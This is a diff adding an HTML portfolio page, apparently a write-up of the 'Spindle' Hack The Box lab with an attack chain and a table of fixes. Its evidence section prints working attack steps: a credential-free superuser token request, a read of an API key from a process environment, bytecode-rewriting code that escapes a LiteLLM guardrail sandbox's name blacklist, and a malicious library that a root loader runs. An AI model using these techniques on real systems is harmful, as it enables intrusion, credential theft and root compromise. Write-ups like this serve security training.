@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Spindle (Hack The Box, Easy Linux) case study: a shipped default minted an unauthenticated Langflow superuser, a custom component ran code in the application container, the proxy's guardrail tester was escaped through bytecode rewriting, and a root-owned model loader executed a library the service account could write.">
+  <title>Spindle: Case Study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true"><path d="M12 2 4 6v6c0 5 3.4 8.4 8 10 4.6-1.6 8-5 8-10V6l-8-4Z"/><path d="m9 12 2 2 4-4"/></svg>
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#work">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Spindle</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Spindle <span class="glow">/ Easy Linux</span></h1>
+        <p class="lede">The shipped default minted a superuser session on the language flow builder, a custom component turned that session into a shell in the application container, the proxy's own guardrail tester turned a blocked name into host code execution, and a root-owned model loader executed a library the inference account was allowed to write.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/spindle-writeup.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12h7M9 16h7"/></svg>Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/spindle-poc.py"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="m8 8-4 4 4 4m8-8 4 4-4 4M14 4l-4 16"/></svg>Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/spindle-assessment-report.md"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="4" aria-hidden="true"><path d="M4 5h16v14H4zM4 9h16M9 9v10"/></svg>Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">01 / Result</p><h2>What was achieved</h2></div>
+      <div class="grid grid-3"><article class="card"><h3>Default login to container shell</h3><p>The flow builder answered an auto login request with a superuser token because the deployment left the feature on, which is the shipped default before 1.10.1. A custom component then ran code in the application container under the account the service runs as.</p><span class="tag good">foothold</span></article><article class="card"><h3>Guardrail escape to host execution</h3><p>The application's model key reached the proxy on the host bridge, whose guardrail tester compiles attacker Python. Its name blacklist was defeated by rewriting bytecode rather than by spelling, which recovered the interpreter's own import machinery and ran commands as the proxy account.</p><span class="tag good">user flag</span></article><article class="card"><h3>Writable model package to root</h3><p>A root-owned loader watched a manifest inside a directory owned by the inference account. A compiled library listed as a custom operation was opened with dlopen by the root process, and its constructor read the second flag before any registration symbol was required.</p><span class="tag good">root flag</span></article></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">02 / Attack chain</p><h2>How the box fell</h2><p>Every step was re-executed against the assigned lab host; public material was used only to identify the product and its fixed version.</p></div>
+      <ol class="steps"><li class="step"><strong>Name the application</strong><span>The certificate name resolved to a single virtual host fronted by nginx, and the page body was a flow builder that reported its own version on an unauthenticated endpoint.</span></li><li class="step"><strong>Ask for a session that should not exist</strong><span>The auto login route returned an access token without credentials. The token identified a superuser, so no authentication step was needed at all.</span></li><li class="step"><strong>Turn a component into a shell</strong><span>Created a flow whose custom component raises an exception carrying command output, built it and ran it. The output arrived in the build response, as the account the container runs as.</span></li><li class="step"><strong>Read the key the container was given</strong><span>The container's environment held the model key the application uses, and the bridge address belonged to the host, which answered on the proxy port.</span></li><li class="step"><strong>Break the guardrail, not the words</strong><span>The tester executed code with a name blacklist and no builtins. Rebuilding the blocked attribute names and rewriting a generator's bytecode reached the sandbox function's globals, and from there the import machinery, which ran commands as the proxy account and yielded the user flag.</span></li><li class="step"><strong>Let root load the payload</strong><span>The model loader ran as root and a path unit re-ran it whenever the manifest changed. The package directory belonged to the inference account, so a compiled library added to the custom operations list was opened by the root process and read the second flag.</span></li></ol>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head"><p class="eyebrow">03 / Findings</p><h2>Weaknesses and fixes</h2></div>
+      <div class="table-wrap"><table><thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead><tbody><tr><td>Auto login enabled, so an unauthenticated request receives a superuser token</td><td class="sev critical">Critical</td><td>Disable the feature, set an administrator password at deploy time, and pin a release that removes the default.</td></tr><tr><td>Custom components execute arbitrary Python in the application process</td><td class="sev critical">Critical</td><td>Treat flow authoring as code execution: restrict authorship, run flows in a sandbox with a restricted namespace and no ambient credentials.</td></tr><tr><td>The application's model key is readable from its own container and carries proxy privileges</td><td class="sev high">High</td><td>Inject keys at runtime from a secret store, scope them per workload, and keep credential-bearing processes out of container environments.</td></tr><tr><td>The proxy's guardrail test endpoint compiles attacker code behind a text blacklist</td><td class="sev critical">Critical</td><td>Upgrade past the fixed release, disable the tester outside development, and never run the proxy as a privileged account.</td></tr><tr><td>Real interpreter globals are reachable from the sandbox through any helper function</td><td class="sev critical">Critical</td><td>Isolate untrusted code in a separate process with no ambient authority rather than filtering source text in the same interpreter.</td></tr><tr><td>The model package is owned by the account that runs inference, and the loader trusts a manifest it cannot authenticate</td><td class="sev critical">Critical</td><td>Ship models read-only from a root-owned path, verify signatures before load, and allowlist the libraries a manifest may name.</td></tr><tr><td>A path unit reloads whatever the manifest names as soon as the file changes</td><td class="sev high">High</td><td>Trigger on a verified artifact and a controlled release step, not on any write to a mutable directory.</td></tr><tr><td>No alerting on manifest changes or guardrail executions</td><td class="sev medium">Medium</td><td>Log and alert on model package writes, loader invocations and guardrail test calls, including the calling key.</td></tr></tbody></table></div>
+      <div class="callout"><p>The interesting failure is the second one. The guardrail was not bypassed by finding a missing word in the blacklist: the words were reconstructed, and the interpreter was asked to load an attribute the filter never saw. Content filters over source text cannot hold a boundary that the runtime hands back on request.</p></div>
+    </div></section>
+    <section><div class="wrap">
+      <div class="section-head">
+        <p class="eyebrow">04 / Evidence</p>
+        <h2>Key commands</h2>
+      </div>
+      <pre><code># the version endpoint is unauthenticated, and the session needs no credentials
+curl -s -H 'Host: &lt;vhost&gt;' http://&lt;target&gt;/api/v1/version
+curl -s -H 'Host: &lt;vhost&gt;' http://&lt;target&gt;/api/v1/auto_login
+#  -&gt;  {"access_token": "&lt;redacted&gt;", "token_type": "bearer"}
+
+# a custom component raises; the build response carries the output
+POST /api/v1/flows/          { "data": { "nodes": [ ... "template": { "code": { "value": "&lt;payload&gt;" } } ] } }
+POST /api/v1/build/&lt;flow&gt;/flow
+#  -&gt;  uid=1000(user) gid=0(root) groups=0(root)
+
+# the container's own environment holds the key its model calls use
+tr '\0' '\n' &lt; /proc/1/environ | grep -i api_key
+
+# the guardrail tester compiles, so the blacklist is the only boundary
+POST http://&lt;bridge&gt;:4000/guardrails/test_custom_code
+#  blocked:  __globals__, __subclasses__, __import__, open, getattr, vars, globals, eval
+#  names are text, so build them instead:
+gn = "_"+"_gl"+"ob"+"als"+"_"+"_"
+obj = str.mro()[1]
+def g(fn):
+    yield fn.placeholder
+obj.__setattr__(g, "_"+"_co"+"de_"+"_", g(None).gi_code.replace(co_names=(gn,)))
+for v in g(block):        # block is a sandbox helper; v is its __globals__
+    gd = v
+imp = gd["_"+"_bu"+"ilt"+"ins"+"_"+"_"]["_"+"_im"+"po"+"rt_"+"_"]
+imp("os").popen("id").read()
+#  -&gt;  uid=1001(litellm) gid=1001(litellm)
+
+# root loads what the manifest names, and the package is the account's to write
+ls -la /var/lib/spindle/models/current      # writable by the inference account
+systemctl list-units --type=path            # a unit watches the manifest
+gcc -shared -fPIC -o &lt;package&gt;/evil.so &lt;payload.c&gt;
+# manifest: "custom_ops": ["evil.so"]
+#  -&gt;  uid=0(root) gid=0(root) groups=0(root)</code></pre>
+    </div></section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Spindle case study · ktito254</span><span>Authorized lab work only · © <span id="year">2026</span></span></div></footer>
+</body>
+</html>
